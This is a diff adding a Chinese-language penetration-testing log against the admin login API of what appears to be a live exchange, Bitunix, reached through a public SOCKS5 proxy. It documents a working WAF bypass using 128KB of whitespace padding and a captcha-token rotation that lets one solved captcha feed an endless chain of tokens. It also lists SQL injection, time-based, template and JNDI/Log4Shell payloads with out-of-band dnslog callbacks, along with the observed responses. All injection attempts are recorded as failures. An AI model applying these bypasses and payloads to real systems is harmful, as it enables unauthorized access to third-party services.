@@ -1,0 +1,26 @@
+# bdadmin /bd-admin/api/public/v1/login 注入面（已证否）
+
+## 信道：128KB 体前 pad 可绕过 Bitunix 边缘 WAF（但只解决"送达"，不解决"可注入"）
+- 裸 `{"account":"x@a.com' OR '1'='1","password":md5(x)}` → `403 / 2710B / sha16=186ec6e0f86bcba8`，body `<title>Access restricted</title>`（Bitunix 自有 WAF）
+- 同一 JSON 前置 131072 字节空白（JSON 前导空白合法）→ `200 / 68B` `{"code":"1","msg":"need picVerifyToken"}`（应用层）
+- 该通道在 `socks5h://142.54.239.1:4145` 出口、`bdadmin.bitunix.fun` 与 `bdadmin.bitunix.com`（Chrome UA）上都成立
+
+## 令牌
+- `/pic_verify` 现场铸四元组（KB 1007）→ `200/68B {"code":"0","msg":"suc","result":"<32hex>"}`
+- 每次 login/confirm_login 响应头 `pic-verify-token` 轮换 → 一次图验即可无限续链（KB 1008）
+- `.fun` 铸的 token 在 `.com` 首次消费也有效（回 code5 + 轮换），即首次消费不绑宿主
+
+## 阴性结论（带合法 token + 128KB pad，42 发）
+| 字段 | 载荷 | 响应 |
+|---|---|---|
+| account | `x@a.com' OR '1'='1` / `...'-- -` / `x@a.com'` / `x@a.com'/**/OR/**/1=1#` / `SLEEP(4)` / `pg_sleep(4)` / 布尔对 / `\'` / 数组 / 重复键 / `${jndi:dns://…}` | 全 `200/50B sha16=3c7acef9de9bc92e` `{"code":"2","msg":"Parameter error"}` |
+| password | `' OR '1'='1` / `x' OR 1=1-- -` / `x' OR 1=1#` / `'/**/OR/**/1=1#` / `'` / `x' AND SLEEP(4)-- -` / `${7*7}` / `${jndi:ldap://…}` | 全 `200/65B sha16=df174f8544dd4be2` `{"code":"5","msg":"Incorrect username or password"}`，SLEEP(4) 耗时 0.64~1.12s（与基线同区间） |
+| 额外字段 | `username` / `rememberMe` 任意串（含 `${jndi:ldap://…}`） | 静默接受、无效果，仍 code5 |
+
+- OOB：dnslog.cn 自检 `self61079*.4zugss.dnslog.cn` 于 11:11:09 入账（管线有效），随后 password/rememberMe/username 三发 `${jndi:…}` 在 +30/60/90/120s 轮询零回连。
+- confirm_login 同 pad：`{}`→code2；`{token,verificationCode}`→`200/54B code7`；`{token:"",account,password}`→code2；无会话 cookie。
+
+## 判读
+- `code2` = DTO 参数校验失败（字段没进查询），**不是** WAF 拦、也不是"注入失败"的证据——它证明 account 有邮箱格式白名单类校验。
+- `code5` 与良性基线 sha16 完全相同且无时延分叉 ⇒ password 未参与字符串拼接（先摘要/参数化）。
+- 证伪条件：account 任一载荷出现 code5 并随引号/布尔分叉，或 password 的 SLEEP(4) 出现 ≥3s 时延 / 500 栈，则上述阴性不成立。
